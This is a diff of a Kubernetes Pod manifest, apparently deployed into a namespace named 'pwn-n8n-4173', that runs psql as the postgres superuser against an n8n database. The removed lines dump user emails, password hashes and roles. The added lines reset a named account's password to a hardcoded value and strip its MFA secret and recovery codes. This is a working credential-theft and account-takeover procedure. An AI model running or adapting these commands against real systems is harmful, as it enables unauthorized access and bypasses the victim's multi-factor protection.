@@ -1,7 +1,7 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: n8nuser2
+  name: n8nreset
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
@@ -17,14 +17,14 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====U2-START====="
-      echo "--- user columns ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name, data_type FROM information_schema.columns WHERE table_name='user' ORDER BY ordinal_position" 2>&1
-      echo "--- user rows (id, email, pw-hash-prefix, pw-hash-full) ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, email, \"password\" FROM \"user\"" 2>&1
-      echo "--- role table ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM role" 2>&1
-      echo "--- project_relation columns ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name FROM information_schema.columns WHERE table_name='project_relation' ORDER BY ordinal_position" 2>&1
-      echo "=====U2-END====="
+      echo "=====RESET-START====="
+      echo "--- ORIGINAL state (mfaEnabled, disabled, roleSlug) ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT \"mfaEnabled\", \"disabled\", \"roleSlug\" FROM \"user\" WHERE email='mis@acemcbohol.com'" 2>&1
+      echo "--- enable pgcrypto + generate bcrypt + reset password + disable mfa ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "CREATE EXTENSION IF NOT EXISTS pgcrypto" 2>&1
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -c "SELECT crypt('N8nTempR3c0v3ry!2026', gen_salt('bf', 10))" 2>&1
+      psql -h 172.16.10.101 -U postgres -d n8n -c "UPDATE \"user\" SET \"password\"=crypt('N8nTempR3c0v3ry!2026', gen_salt('bf', 10)), \"mfaEnabled\"=false, \"mfaSecret\"=NULL, \"mfaRecoveryCodes\"=NULL WHERE email='mis@acemcbohol.com'" 2>&1
+      echo "--- VERIFY new state ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT \"mfaEnabled\", \"disabled\", \"roleSlug\", left(\"password\",7) FROM \"user\" WHERE email='mis@acemcbohol.com'" 2>&1
+      echo "=====RESET-END====="
       sleep 60
